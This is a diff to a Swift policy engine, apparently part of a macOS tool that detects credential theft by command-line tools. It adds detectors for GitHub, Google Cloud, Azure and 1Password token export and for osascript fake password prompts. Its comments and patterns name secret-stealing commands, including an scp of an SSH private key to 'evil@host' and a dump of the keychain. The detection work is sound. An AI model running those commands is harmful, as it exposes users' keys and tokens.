@@ -55,14 +55,22 @@ public final class PolicyEngine: @unchecked Sendable {
         // so legitimate SSH clients (`ssh`, `ssh-add`, `scp`, `sftp`, `git`) are audited as authorized owners while
         // unauthorized processes connecting to `SSH_AUTH_SOCK` are caught as `.sshAgentAbuse`.
         let isAgentSocket = ProcessInspector.isSSHAgentSocketPath(normalized, homeDirectory: homeDirectory)
+        if isAgentSocket,
+           vaults.contains(where: { $0.id == "shell.ssh" && $0.mode == .disabled }) {
+            // When SSH vault monitoring is explicitly disabled, never route container-hosted `SSH_AUTH_SOCK` sockets
+            // (e.g. 1Password `agent.sock` or GnuPG `S.gpg-agent.ssh`) into `pm.1password` or `shell.gnupg`.
+            return nil
+        }
 
-        // Explicit ownerless protection overrides overlapping catalog owners, but not canaries.
-        var bestMatch: (vault: ProtectedVault, score: (Int, Int))?
+        // User-defined custom vaults override built-in catalog vaults, while among custom vaults longer
+        // (more specific) path prefixes win first so a child custom vault with designated owners is never
+        // shadowed by a broader parent ownerless custom vault.
+        var bestMatch: (vault: ProtectedVault, score: (Int, Int, Int, Int))?
 
         for (index, vault) in vaults.enumerated() where vault.mode != .disabled {
             if isAgentSocket && vault.id == "shell.ssh" {
                 if bestMatch == nil || bestMatch!.score.0 < 1 {
-                    bestMatch = (vault, (1, 0))
+                    bestMatch = (vault, (1, 0, 0, 0))
                 }
                 continue
             }
@@ -85,16 +93,17 @@ public final class PolicyEngine: @unchecked Sendable {
                             continue
                         }
                     }
-                    let priority: Int
+                    let topPriorityTier: Int
                     switch vault.category {
                     case .canaryTrap:
-                        priority = 3
+                        topPriorityTier = 2
                     case .agentWorkspace:
-                        priority = -1
+                        topPriorityTier = -1
                     default:
-                        priority = vault.isOwnerlessCustomVault ? 2 : 0
+                        topPriorityTier = (vault.id == "pm.thieftblock") ? 1 : 0
                     }
-                    let score = (priority, normCandidate.count)
+                    let customSpecialization = (vault.category == .custom) ? 1 : 0
+                    let score = (topPriorityTier, normCandidate.count, customSpecialization, vault.isOwnerlessCustomVault ? 1 : 0)
                     if bestMatch == nil || score > bestMatch!.score {
                         bestMatch = (vault, score)
                     }
@@ -127,10 +136,16 @@ public final class PolicyEngine: @unchecked Sendable {
         path: String,
         vaults: [ProtectedVault],
         globalMode: VaultProtectionMode,
-        homeDirectory: String = FileManager.default.homeDirectoryForCurrentUser.path
+        homeDirectory: String = FileManager.default.homeDirectoryForCurrentUser.path,
+        normalizedPrefixes: [[String]]? = nil
     ) -> Bool {
         guard globalMode != .disabled else { return true }
-        guard let vault = matchingVault(forPath: path, in: vaults, homeDirectory: homeDirectory) else {
+        guard let vault = matchingVault(
+            forPath: path,
+            in: vaults,
+            homeDirectory: homeDirectory,
+            normalizedPrefixes: normalizedPrefixes
+        ) else {
             return true
         }
         switch Self.resolveEffectiveMode(globalMode: globalMode, vaultMode: vault.mode) {
@@ -151,6 +166,7 @@ public final class PolicyEngine: @unchecked Sendable {
         rules: [TrustRule],
         globalMode: VaultProtectionMode = .armedHold,
         homeDirectory: String = FileManager.default.homeDirectoryForCurrentUser.path,
+        normalizedPrefixes: [[String]]? = nil,
         now: Date = Date()
     ) -> PolicyDecision? {
         evaluateFileAccessInternal(
@@ -161,6 +177,7 @@ public final class PolicyEngine: @unchecked Sendable {
             rules: rules,
             globalMode: globalMode,
             homeDirectory: homeDirectory,
+            normalizedPrefixes: normalizedPrefixes,
             now: now,
             fromPayloadMatch: false,
             directVNodeOpen: detectionLayer == "VNode/libproc" && operation == "open file observed",
@@ -176,13 +193,19 @@ public final class PolicyEngine: @unchecked Sendable {
         rules: [TrustRule],
         globalMode: VaultProtectionMode,
         homeDirectory: String,
+        normalizedPrefixes: [[String]]? = nil,
         now: Date,
         fromPayloadMatch: Bool,
         directVNodeOpen: Bool = false,
         readOnlyDirectory: Bool = false
     ) -> PolicyDecision? {
         guard globalMode != .disabled else { return nil }
-        guard let initialVault = matchingVault(forPath: touchedPath, in: vaults, homeDirectory: homeDirectory) else {
+        guard let initialVault = matchingVault(
+            forPath: touchedPath,
+            in: vaults,
+            homeDirectory: homeDirectory,
+            normalizedPrefixes: normalizedPrefixes
+        ) else {
             return nil
         }
 
@@ -252,9 +275,26 @@ public final class PolicyEngine: @unchecked Sendable {
                 reason: "\(actor.displayChain) followed workspace link '\(touchedPath)' outside workspace boundary \(vault.name) to '\(escapedTarget)'."
             )
         }
-        if let allowRule = matchingRules.first(where: {
-            $0.action == .allow
-                && (!vault.isOwnerlessCustomVault || $0.vaultID == vault.id)
+        let multiToolScopedVaultIDs: Set<String> = [
+            "shell.tokens", "shell.cloudkube", "shell.ai_agents", "shell.cloud_clis", "shell.aws"
+        ]
+        if let allowRule = matchingRules.first(where: { rule in
+            guard rule.action == .allow,
+                  (!vault.isOwnerlessCustomVault || rule.vaultID == vault.id) else {
+                return false
+            }
+            if rule.allowedPID == nil,
+               multiToolScopedVaultIDs.contains(vault.id),
+               let scopedCLI = Self.resolveScopedRuleCLITool(for: actor, in: vault),
+               !Self.cliMatchesScopedVaultTarget(
+                   processName: scopedCLI,
+                   vaultID: vault.id,
+                   touchedPath: touchedPath,
+                   homeDirectory: homeDirectory
+               ) {
+                return false
+            }
+            return true
         }) {
             return PolicyDecision(
                 vault: vault,
@@ -294,11 +334,11 @@ public final class PolicyEngine: @unchecked Sendable {
             )
         }
 
-        if readOnlyDirectory, vault.id == "browser.firefox",
-           Self.isXProtectDirectoryInspection(actor, path: touchedPath, home: homeDirectory) {
+        if readOnlyDirectory,
+           Self.isXProtectDirectoryInspection(actor, vault: vault, path: touchedPath, home: homeDirectory) {
             return PolicyDecision(vault: vault, touchedPath: touchedPath, operation: operation,
                                   verdict: .allowed, threatKind: .ownerAccess,
-                                  reason: "Verified XProtect opened a Firefox directory read-only.")
+                                  reason: "Verified XProtect inspected a \(vault.name) directory read-only.")
         }
 
         // 4. Verify Genuine Vault Owner Identity
@@ -415,6 +455,7 @@ public final class PolicyEngine: @unchecked Sendable {
         rules: [TrustRule],
         globalMode: VaultProtectionMode = .armedHold,
         homeDirectory: String = FileManager.default.homeDirectoryForCurrentUser.path,
+        normalizedPrefixes: [[String]]? = nil,
         now: Date = Date()
     ) -> PolicyDecision? {
         guard var decision = evaluateFileAccessInternal(
@@ -425,6 +466,7 @@ public final class PolicyEngine: @unchecked Sendable {
             rules: rules,
             globalMode: globalMode,
             homeDirectory: homeDirectory,
+            normalizedPrefixes: normalizedPrefixes,
             now: now,
             fromPayloadMatch: true
         ) else {
@@ -473,6 +515,164 @@ public final class PolicyEngine: @unchecked Sendable {
 
     // MARK: - Owner-Tool Transfer Detection
 
+    private static let versionableCLIToolNames: Set<String> = [
+        "gh", "psql", "pg_dump", "pg_restore", "mysql", "mysqldump",
+        "gpg", "kubectl", "helm", "k9s", "terraform", "tofu",
+        "cargo", "docker", "aws", "sam", "az", "gcloud", "gsutil", "bq",
+        "git", "ssh", "scp", "sftp", "bun", "uv", "op"
+    ]
+
+    /// Maps version-suffixed CLI binary names (such as `gh-2.103.3`, `psql-17`, `gpg-2.4`) back to their canonical
+    /// tool identifier without altering hyphenated sub-tools (`ssh-keygen`, `git-remote-https`, `docker-buildx`).
+    public static func canonicalVersionedCLIToolName(_ rawName: String) -> String {
+        if versionableCLIToolNames.contains(rawName) {
+            return rawName
+        }
+        let lower = rawName.lowercased()
+        if versionableCLIToolNames.contains(lower) {
+            return lower
+        }
+        guard let dashIdx = lower.firstIndex(of: "-") else {
+            return rawName
+        }
+        let base = String(lower[..<dashIdx])
+        let suffix = lower[lower.index(after: dashIdx)...]
+        guard versionableCLIToolNames.contains(base),
+              let firstChar = suffix.first,
+              firstChar.isASCII && firstChar.isNumber,
+              suffix.allSatisfy({ $0.isASCII && ($0.isNumber || $0.isLetter || $0 == "." || $0 == "_" || $0 == "-") }) else {
+            return rawName
+        }
+        return base
+    }
+
+    /// Recognizes official `#!` / wrapper CLI tools (`npm`, `pnpm`, `yarn`, `twine`, `gem`, `bundle`, `composer`,
+    /// `az`, `gcloud`, `gsutil`, `bq`, `aws`, `sam`) executed under their language runtime (`node`, `python*`, `ruby*`, `php*`).
+    /// Never matches inline `-c`/`-e` evaluations or invocations carrying `-r`/`--require`/`--import` preload flags (`CWE-863`).
+    static func resolveInterpreterBackedCLITool(
+        processName: String,
+        arguments: [String]
+    ) -> (toolName: String, rawEntrypoint: String, trailingArguments: [String])? {
+        guard arguments.count >= 2,
+              ProcessInfoRecord.isScriptRunner(executablePath: processName, processName: processName),
+              !ProcessInfoRecord.hasInterpreterPreloadOrInteractiveFlags(arguments),
+              let rawEntry = ProcessInspector.extractInterpreterEntrypoint(from: arguments),
+              !rawEntry.isEmpty else {
+            return nil
+        }
+
+        let lowerRuntime = processName.lowercased()
+        let trailing: [String] = {
+            if rawEntry.hasPrefix("module:") {
+                if let mIdx = arguments.firstIndex(of: "-m"), mIdx + 2 <= arguments.count {
+                    return Array(arguments[(mIdx + 2)...])
+                }
+                return []
+            }
+            if let entryIdx = arguments.dropFirst().firstIndex(of: rawEntry) {
+                let next = arguments.index(after: entryIdx)
+                return next < arguments.endIndex ? Array(arguments[next...]) : []
+            }
+            return []
+        }()
+
+        if lowerRuntime == "node" || lowerRuntime == "nodejs" || lowerRuntime.hasPrefix("node") {
+            let base = ProcessInspector.fastLastPathComponent(rawEntry).lowercased()
+            let lowerEntry = rawEntry.lowercased()
+            if base == "npm-cli.js" || base == "npm" {
+                return ("npm", rawEntry, trailing)
+            }
+            if base == "pnpm.cjs" || base == "pnpm" {
+                return ("pnpm", rawEntry, trailing)
+            }
+            if base == "yarn.js" || base == "yarn" {
+                return ("yarn", rawEntry, trailing)
+            }
+            if base == "vercel" || lowerEntry.contains("/vercel/") {
+                return ("vercel", rawEntry, trailing)
+            }
+            if base == "wrangler" || base == "wrangler.js" || lowerEntry.contains("/wrangler/") {
+                return ("wrangler", rawEntry, trailing)
+            }
+            if base == "supabase" || lowerEntry.contains("/supabase/") {
+                return ("supabase", rawEntry, trailing)
+            }
+            if base == "claude" || lowerEntry.contains("/@anthropic-ai/claude-code/") {
+                return ("claude", rawEntry, trailing)
+            }
+            if base == "codex" || base == "codex.js" || lowerEntry.contains("/@openai/codex/") {
+                return ("codex", rawEntry, trailing)
+            }
+            return nil
+        }
+
+        if lowerRuntime.hasPrefix("python") {
+            if rawEntry == "module:azure.cli" {
+                return ("az", rawEntry, trailing)
+            }
+            if rawEntry == "module:twine" {
+                return ("twine", rawEntry, trailing)
+            }
+            if rawEntry.hasPrefix("module:huggingface_hub") {
+                return ("huggingface-cli", rawEntry, trailing)
+            }
+            let base = ProcessInspector.fastLastPathComponent(rawEntry).lowercased()
+            switch base {
+            case "gcloud.py", "gcloud":
+                return ("gcloud", rawEntry, trailing)
+            case "gsutil.py", "gsutil":
+                return ("gsutil", rawEntry, trailing)
+            case "bq.py", "bq":
+                return ("bq", rawEntry, trailing)
+            case "az":
+                return ("az", rawEntry, trailing)
+            case "aws":
+                return ("aws", rawEntry, trailing)
+            case "sam":
+                return ("sam", rawEntry, trailing)
+            case "twine":
+                return ("twine", rawEntry, trailing)
+            case "huggingface-cli", "hf":
+                return ("huggingface-cli", rawEntry, trailing)
+            default:
+                return nil
+            }
+        }
+
+        if lowerRuntime.hasPrefix("ruby") {
+            let base = ProcessInspector.fastLastPathComponent(rawEntry).lowercased()
+            if base == "gem" {
+                return ("gem", rawEntry, trailing)
+            }
+            if base == "bundle" || base == "bundler" {
+                return ("bundle", rawEntry, trailing)
+            }
+            return nil
+        }
+
+        if lowerRuntime.hasPrefix("php") {
+            let base = ProcessInspector.fastLastPathComponent(rawEntry).lowercased()
+            if base == "composer" || base == "composer.phar" {
+                return ("composer", rawEntry, trailing)
+            }
+            return nil
+        }
+
+        return nil
+    }
+
+    private static func resolveOwnerTransferCLI(
+        processName: String,
+        arguments: [String]
+    ) -> (tool: String, commandTokens: [String]) {
+        if let scripted = resolveInterpreterBackedCLITool(processName: processName, arguments: arguments) {
+            return (scripted.toolName, scripted.trailingArguments)
+        }
+        let canon = canonicalVersionedCLIToolName(processName).lowercased()
+        let tokens = arguments.count > 1 ? Array(arguments.dropFirst()) : []
+        return (canon, tokens)
+    }
+
     /// Returns a human-readable reason when a built-in vault-owner CLI is invoked to transfer an explicitly named vault file
     /// to a remote destination (e.g. `scp ~/.ssh/id_ed25519 evil@host:`, `aws s3 cp ~/.aws/credentials s3://bucket`,
     /// `gh gist create ~/.config/gh/hosts.yml`). Pure argv string analysis (no syscalls) so it is safe on the pre-exec hot path.
@@ -484,8 +684,9 @@ public final class PolicyEngine: @unchecked Sendable {
         homeDirectory: String,
         isDirectFileOpen: Bool = false
     ) -> String? {
-        let tool = processName.lowercased()
-        let transferTools: Set<String> = ["scp", "sftp", "git", "aws", "gh", "kubectl", "gsutil", "gcloud", "az", "docker"]
+        let resolvedCLI = resolveOwnerTransferCLI(processName: processName, arguments: arguments)
+        let tool = resolvedCLI.tool
+        let transferTools: Set<String> = ["ssh", "scp", "sftp", "git", "aws", "gh", "kubectl", "gsutil", "gcloud", "az", "docker"]
         guard transferTools.contains(tool) else { return nil }
         let normHome = normalizePath(homeDirectory, homeDirectory: homeDirectory)
         let normMatched = normalizePath(matchedPath, homeDirectory: normHome)
@@ -508,9 +709,8 @@ public final class PolicyEngine: @unchecked Sendable {
                 }
             }
         }
-        guard arguments.count > 1 else { return nil }
-
-        let tokens = Array(arguments.dropFirst())
+        let tokens = resolvedCLI.commandTokens
+        guard !tokens.isEmpty else { return nil }
 
         func refersToVault(_ rawToken: String) -> Bool {
             var token = rawToken
@@ -670,6 +870,15 @@ public final class PolicyEngine: @unchecked Sendable {
         }
 
         switch tool {
+        case "ssh":
+            // Passing a private key file (rather than `ssh_config`) to `ssh -F <file>` leaks raw key lines in verbose config parse errors (`CWE-693`).
+            if let fVal = extractSSHConfigFileOperand(tokens),
+               refersToVault(fVal),
+               isLikelySSHPrivateKeyPath(fVal) {
+                return "was invoked with 'ssh -F' pointing at private key \(displayPath) instead of an SSH config file"
+            }
+            return nil
+
         case "scp":
             let scpOptions: Set<String> = ["-c", "-D", "-F", "-i", "-J", "-l", "-o", "-P", "-S", "-X"]
             let ops = operands(skippingValuesOf: scpOptions)
@@ -739,13 +948,27 @@ public final class PolicyEngine: @unchecked Sendable {
             return nil
 
         case "gh":
+            if Self.isGitHubCLITokenExportCommand(tokens) {
+                return "requested plaintext GitHub OAuth token output"
+            }
             // gh reads ~/.config/gh/hosts.yml implicitly; naming a vault file explicitly is never needed for normal use.
             return hasExplicitVaultOperand()
                 ? "was invoked with \(displayPath) as an explicit upload/request argument"
                 : nil
 
         case "kubectl":
-            let kubeSafeValOpts: Set<String> = ["-n", "--namespace", "-c", "--container", "--context", "--kubeconfig", "--cluster", "--user"]
+            let kubeSafeValOpts: Set<String> = [
+                "-n", "--namespace", "-c", "--container", "--context", "--kubeconfig", "--cluster", "--user",
+                "-o", "--output", "-s", "--server", "-v", "--v", "--vmodule", "--as", "--as-uid", "--as-group",
+                "--token", "--cache-dir", "--certificate-authority", "--client-certificate", "--client-key",
+                "--tls-server-name", "--request-timeout", "--profile", "--profile-output"
+            ]
+            let kubeSafeEqKeys = [
+                "--namespace", "--container", "--context", "--kubeconfig", "--cluster", "--user",
+                "--output", "--server", "--v", "--vmodule", "--as", "--as-uid", "--as-group",
+                "--token", "--cache-dir", "--certificate-authority", "--client-certificate", "--client-key",
+                "--tls-server-name", "--request-timeout", "--profile", "--profile-output"
+            ]
             // The "config" subcommand otherwise looks like a relative operand for ~/.kube/config.
             let isConfigView = operands(skippingValuesOf: kubeSafeValOpts).starts(with: ["config", "view"])
             if isConfigView {
@@ -761,7 +984,7 @@ public final class PolicyEngine: @unchecked Sendable {
             }
             if hasExplicitVaultOperand(
                 allowingValueOptions: kubeSafeValOpts,
-                allowingEqualsKeys: ["--namespace", "--container", "--context", "--kubeconfig", "--cluster", "--user"],
+                allowingEqualsKeys: kubeSafeEqKeys,
                 skippingSubcommand: isConfigView ? "config" : nil
             ) {
                 return "was invoked with \(displayPath) as an explicit copy/secret operand"
@@ -769,12 +992,18 @@ public final class PolicyEngine: @unchecked Sendable {
             return nil
 
         case "gsutil", "gcloud":
+            if tool == "gcloud" && Self.isGCloudTokenExportCommand(tokens) {
+                return "requested plaintext Google Cloud access/identity token output"
+            }
             if hasExplicitVaultOperand() {
                 return "was invoked with \(displayPath) as an explicit copy/payload operand"
             }
             return nil
 
         case "az":
+            if Self.isAzureTokenExportCommand(tokens) {
+                return "requested plaintext Azure access token output"
+            }
             if hasExplicitVaultOperand() {
                 return "was invoked with \(displayPath) as an explicit file/payload operand"
             }
@@ -800,7 +1029,8 @@ public final class PolicyEngine: @unchecked Sendable {
     static func requestsAWSCredentials(_ arguments: [String]) -> Bool {
         let optionsWithValues: Set<String> = [
             "--profile", "--region", "--output", "--query", "--color", "--endpoint-url", "--ca-bundle",
-            "--cli-read-timeout", "--cli-connect-timeout", "--cli-binary-format", "--format"
+            "--cli-read-timeout", "--cli-connect-timeout", "--cli-binary-format", "--format",
+            "--cli-input-json", "--cli-input-yaml", "--starting-token", "--page-size", "--max-items"
         ]
         var operands: [String] = []
         var skipValue = false
@@ -822,6 +1052,202 @@ public final class PolicyEngine: @unchecked Sendable {
         return key.split(separator: ".").contains { sensitive.contains(String($0)) }
     }
 
+    private static func extractPositionalSubcommands(
+        from tokens: [String],
+        optionsWithValues: Set<String>,
+        maxCount: Int = 4
+    ) -> [String] {
+        var ops: [String] = []
+        var skipNext = false
+        for tok in tokens {
+            if skipNext { skipNext = false; continue }
+            if tok == "--" { break }
+            if optionsWithValues.contains(tok) { skipNext = true; continue }
+            if tok.hasPrefix("-") { continue }
+            ops.append(tok.lowercased())
+            if ops.count >= maxCount { break }
+        }
+        return ops
+    }
+
+    static func isGitHubCLITokenExportCommand(_ commandTokens: [String]) -> Bool {
+        let ghValueOpts: Set<String> = ["-R", "--repo", "-h", "--hostname"]
+        let ops = extractPositionalSubcommands(from: commandTokens, optionsWithValues: ghValueOpts, maxCount: 3)
+        guard ops.first == "auth", ops.count >= 2 else { return false }
+        if ops[1] == "token" { return true }
+        if ops[1] == "status" {
+            return commandTokens.contains { tok in
+                if tok == "--show-token" || tok == "-t" { return true }
+                if tok.hasPrefix("-"), !tok.hasPrefix("--"), tok.count > 2, tok.dropFirst().allSatisfy(\.isLetter) {
+                    return tok.dropFirst().contains("t")
+                }
+                return false
+            }
+        }
+        return false
+    }
+
+    static func isGCloudTokenExportCommand(_ commandTokens: [String]) -> Bool {
+        let gcloudValueOpts: Set<String> = [
+            "--project", "--account", "--configuration", "--impersonate-service-account",
+            "--format", "--verbosity", "--billing-project", "--universe-domain"
+        ]
+        let ops = extractPositionalSubcommands(from: commandTokens, optionsWithValues: gcloudValueOpts, maxCount: 4)
+        guard ops.first == "auth", ops.count >= 2 else { return false }
+        if ops[1] == "print-access-token" || ops[1] == "print-identity-token" {
+            return true
+        }
+        if ops.count >= 3 && ops[1] == "application-default" && ops[2] == "print-access-token" {
+            return true
+        }
+        return false
+    }
+
+    static func isAzureTokenExportCommand(_ commandTokens: [String]) -> Bool {
+        let azValueOpts: Set<String> = [
+            "--subscription", "-s", "--resource", "--resource-type", "--tenant", "-t",
+            "--output", "-o", "--query", "--scope"
+        ]
+        let ops = extractPositionalSubcommands(from: commandTokens, optionsWithValues: azValueOpts, maxCount: 3)
+        return ops.starts(with: ["account", "get-access-token"])
+    }
+
+    static func is1PasswordSecretExtractionCommand(
+        processName: String,
+        arguments: [String],
+        isInlineShell: Bool
+    ) -> Bool {
+        let lowerName = processName.lowercased()
+        let lowerArgs = arguments.joined(separator: " ").lowercased()
+        if isInlineShell {
+            guard lowerArgs.contains("op://")
+                || lowerArgs.contains("op read ")
+                || lowerArgs.contains("op item get ")
+                || lowerArgs.contains("op document get ")
+                || lowerArgs.contains("op run ")
+                || lowerArgs.contains("op inject")
+                || (lowerArgs.contains("op signin") && lowerArgs.contains("--raw")) else {
+                return false
+            }
+            if lowerArgs.contains("op item get ") {
+                return lowerArgs.contains("--reveal")
+                    || lowerArgs.contains("--format")
+                    || lowerArgs.contains("--fields")
+            }
+            return true
+        }
+        guard lowerName == "op" else { return false }
+        if arguments.dropFirst().contains(where: { $0.lowercased().contains("op://") }) {
+            return true
+        }
+        let opGlobalValOpts: Set<String> = ["--account", "--session", "--config", "--cache"]
+        let ops = extractPositionalSubcommands(from: Array(arguments.dropFirst()), optionsWithValues: opGlobalValOpts, maxCount: 3)
+        guard let first = ops.first else { return false }
+        switch first {
+        case "read", "run", "inject":
+            return true
+        case "document":
+            return ops.count >= 2 && ops[1] == "get"
+        case "signin":
+            return arguments.dropFirst().contains { $0.lowercased() == "--raw" }
+        case "item":
+            guard ops.count >= 2 && ops[1] == "get" else { return false }
+            return arguments.dropFirst().contains { tok in
+                let l = tok.lowercased()
+                return l == "--reveal"
+                    || l == "--format"
+                    || l.hasPrefix("--format=")
+                    || l == "--fields"
+                    || l.hasPrefix("--fields=")
+            }
+        default:
+            return false
+        }
+    }
+
+    private static func extractSSHConfigFileOperand(_ commandTokens: [String]) -> String? {
+        var idx = 0
+        while idx < commandTokens.count {
+            let tok = commandTokens[idx]
+            if tok == "--" { break }
+            if tok == "-F", idx + 1 < commandTokens.count {
+                return commandTokens[idx + 1]
+            }
+            if tok.hasPrefix("-F"), tok.count > 2, !tok.hasPrefix("--") {
+                return String(tok.dropFirst(2))
+            }
+            idx += 1
+        }
+        return nil
+    }
+
+    private static func isLikelySSHPrivateKeyPath(_ rawPath: String) -> Bool {
+        let base = ProcessInspector.fastLastPathComponent(rawPath).lowercased()
+        guard !base.isEmpty, !base.hasSuffix(".pub"), base != "config", !base.hasPrefix("known_hosts"), base != "authorized_keys" else {
+            return false
+        }
+        return base.hasPrefix("id_")
+            || base.hasSuffix(".pem")
+            || base.hasSuffix(".key")
+            || base.contains("_rsa")
+            || base.contains("_ed25519")
+            || base.contains("_ecdsa")
+    }
+
+    static func containsOsascriptHiddenAnswerPrompt(_ lowerText: String) -> Bool {
+        let hasDialog = lowerText.contains("display dialog") || lowerText.contains("displaydialog")
+        let hasHidden = lowerText.contains("hidden answer") || lowerText.contains("hiddenanswer")
+        return hasDialog && hasHidden
+    }
+
+    static func hasOsascriptFileHiddenAnswerPrompt(
+        arguments: [String],
+        homeDirectory: String
+    ) -> Bool {
+        guard arguments.count >= 2 else { return false }
+        let osaValFlags: Set<String> = ["-l", "-s"]
+        var idx = 1
+        while idx < arguments.count {
+            let arg = arguments[idx]
+            if arg == "-e" || arg.hasPrefix("-e") {
+                return false
+            }
+            if arg == "--" {
+                idx += 1
+                break
+            }
+            if osaValFlags.contains(arg) {
+                idx += 2
+                continue
+            }
+            if arg.hasPrefix("-") {
+                idx += 1
+                continue
+            }
+            let expanded = arg.hasPrefix("~/")
+                ? homeDirectory + String(arg.dropFirst(1))
+                : arg
+            guard expanded.hasPrefix("/") else { return false }
+            // Check plain-text `.applescript` / `.js` JXA script files AND ASCII literals inside compiled `.scpt` files
+            let fd = open(expanded, O_RDONLY | O_NONBLOCK | O_NOFOLLOW | O_CLOEXEC)
+            guard fd >= 0 else { return false }
+            defer { close(fd) }
+            var st = stat()
+            guard fstat(fd, &st) == 0, (st.st_mode & S_IFMT) == S_IFREG, st.st_size > 0 else {
+                return false
+            }
+            let cap = min(Int(st.st_size), 262_144)
+            var buf = [UInt8](repeating: 0, count: cap)
+            let n = Darwin.read(fd, &buf, cap)
+            guard n > 0 else { return false }
+            // Replace NUL/binary bytes with spaces so both plain UTF-8 scripts and compiled `.scpt` string tables scan cleanly
+            let asciiClean = String(decoding: buf.prefix(n).map { ($0 >= 0x20 && $0 < 0x7F) || $0 == 0x0A ? $0 : 0x20 }, as: UTF8.self)
+                .lowercased()
+            return containsOsascriptHiddenAnswerPrompt(asciiClean)
+        }
+        return false
+    }
+
     /// Detects command-line credential harvesting techniques common to macOS infostealers
     /// (e.g., `security find-generic-password -w -s "Chrome Safe Storage"`, `security dump-keychain`,
     /// `osascript` fake hidden-answer prompts, supply-chain `ssh-add` agent queries, and `pbpaste` clipboard scraping).
@@ -841,7 +1267,9 @@ public final class PolicyEngine: @unchecked Sendable {
         let isInlineShell = ["sh", "bash", "zsh", "dash", "ksh", "fish"].contains(name)
             && Self.hasInlineShellCommandFlag(actor.arguments)
 
-        if name == "aws", Self.requestsAWSCredentials(actor.arguments),
+        let resolvedCLI = Self.resolveOwnerTransferCLI(processName: actor.processName, arguments: actor.arguments)
+        let awsTokens = [resolvedCLI.tool] + resolvedCLI.commandTokens
+        if resolvedCLI.tool == "aws", Self.requestsAWSCredentials(awsTokens),
            let vault = vaults.first(where: { $0.id == "shell.aws" && $0.mode != .disabled }) {
             let mode = Self.resolveEffectiveMode(globalMode: globalMode, vaultMode: vault.mode)
             let target = "AWS credentials"
@@ -852,6 +1280,51 @@ public final class PolicyEngine: @unchecked Sendable {
             return PolicyDecision(vault: vault, touchedPath: target, operation: "exports",
                                   verdict: Self.unauthorizedVerdict(for: mode), threatKind: .heuristicDataLeak,
                                   reason: "AWS CLI requested plaintext credential output.")
+        }
+
+        let isGHTokenExport = (resolvedCLI.tool == "gh" && Self.isGitHubCLITokenExportCommand(resolvedCLI.commandTokens))
+            || (isInlineShell && (lowerArgs.contains("gh auth token") || (lowerArgs.contains("gh auth status") && (lowerArgs.contains("--show-token") || lowerArgs.contains(" -t")))))
+        if isGHTokenExport,
+           let vault = vaults.first(where: { $0.id == "shell.tokens" && $0.mode != .disabled }) {
+            let mode = Self.resolveEffectiveMode(globalMode: globalMode, vaultMode: vault.mode)
+            let target = "GitHub CLI token export (gh auth)"
+            if let rule = Self.evaluateCLITrustRules(actor: actor, vault: vault, effectiveMode: mode,
+                                                   touchedPath: target, operation: "exports", rules: rules, now: now) {
+                return rule
+            }
+            return PolicyDecision(
+                vault: vault,
+                touchedPath: target,
+                operation: "exports",
+                verdict: Self.unauthorizedVerdict(for: mode),
+                threatKind: .heuristicDataLeak,
+                reason: "\(actor.displayChain) requested plaintext GitHub OAuth token output via `gh auth`."
+            )
+        }
+
+        let isGCloudTokenExport = (resolvedCLI.tool == "gcloud" && Self.isGCloudTokenExportCommand(resolvedCLI.commandTokens))
+            || (isInlineShell && lowerArgs.contains("gcloud ") && (lowerArgs.contains("print-access-token") || lowerArgs.contains("print-identity-token")))
+        let isAzTokenExport = (resolvedCLI.tool == "az" && Self.isAzureTokenExportCommand(resolvedCLI.commandTokens))
+            || (isInlineShell && lowerArgs.contains("az ") && lowerArgs.contains("account get-access-token"))
+        if isGCloudTokenExport || isAzTokenExport {
+            let preferredVaultID = isAzTokenExport ? "shell.azure" : "shell.cloudkube"
+            if let vault = vaults.first(where: { $0.id == preferredVaultID && $0.mode != .disabled }) {
+                let mode = Self.resolveEffectiveMode(globalMode: globalMode, vaultMode: vault.mode)
+                let cliLabel = isGCloudTokenExport ? "gcloud auth" : "az account get-access-token"
+                let target = "Cloud CLI token export (\(cliLabel))"
+                if let rule = Self.evaluateCLITrustRules(actor: actor, vault: vault, effectiveMode: mode,
+                                                       touchedPath: target, operation: "exports", rules: rules, now: now) {
+                    return rule
+                }
+                return PolicyDecision(
+                    vault: vault,
+                    touchedPath: target,
+                    operation: "exports",
+                    verdict: Self.unauthorizedVerdict(for: mode),
+                    threatKind: .heuristicDataLeak,
+                    reason: "\(actor.displayChain) requested plaintext cloud access token output via `\(cliLabel)`."
+                )
+            }
         }
 
         // A. `/usr/bin/security` Keychain password & private-key extraction (direct, `-i`/`-p` stdin batch mode, or wrapped in `sh -c`)
@@ -906,10 +1379,16 @@ public final class PolicyEngine: @unchecked Sendable {
             )
         }
 
-        // B. `osascript` fake macOS password prompt (`display dialog ... hidden answer`, direct or wrapped in `sh -c`)
-        if (name == "osascript" || (isInlineShell && lowerArgs.contains("osascript")))
-            && lowerArgs.contains("display dialog")
-            && lowerArgs.contains("hidden answer") {
+        // B. `osascript` fake macOS password prompt (`display dialog ... hidden answer`, JXA `displayDialog ... hiddenAnswer`,
+        //    inline `-e`, wrapped in `sh -c`, or executed from an `.applescript` / `.js` / `.scpt` file operand — `CWE-693`)
+        let isOsascriptHiddenPrompt = (
+            (name == "osascript" || (isInlineShell && lowerArgs.contains("osascript")))
+            && Self.containsOsascriptHiddenAnswerPrompt(lowerArgs)
+        ) || (
+            name == "osascript"
+            && Self.hasOsascriptFileHiddenAnswerPrompt(arguments: actor.arguments, homeDirectory: homeDirectory)
+        )
+        if isOsascriptHiddenPrompt {
             guard let keychainVault = vaults.first(where: { $0.id == "pm.keychain" && $0.mode != .disabled }) else {
                 return nil
             }
@@ -1051,14 +1530,10 @@ public final class PolicyEngine: @unchecked Sendable {
             )
         }
 
-        // F. 1Password CLI (`op`) plaintext secret extraction (`op read op://...`, `op item get ... --reveal`, `op document get`)
-        let is1PasswordCLI = (name == "op") || (isInlineShell && (lowerArgs.contains("op read ") || lowerArgs.contains("op item get ") || lowerArgs.contains("op document get ")))
-        if is1PasswordCLI {
-            let isSecretRead = lowerArgs.contains("op://")
-                || lowerArgs.contains(" read ")
-                || (lowerArgs.contains("item get") && lowerArgs.contains("--reveal"))
-                || lowerArgs.contains("document get")
-            if isSecretRead {
+        // F. 1Password CLI (`op`) plaintext secret extraction (`op read`, `op://`, `op item get --reveal/--format/--fields`,
+        //    `op document get`, `op run`, `op inject`, `op signin --raw`)
+        if Self.is1PasswordSecretExtractionCommand(processName: name, arguments: actor.arguments, isInlineShell: isInlineShell) {
+            if true {
                 guard let opVault = vaults.first(where: { $0.id == "pm.1password" && $0.mode != .disabled }) else {
                     return nil
                 }
@@ -1089,20 +1564,50 @@ public final class PolicyEngine: @unchecked Sendable {
         }
 
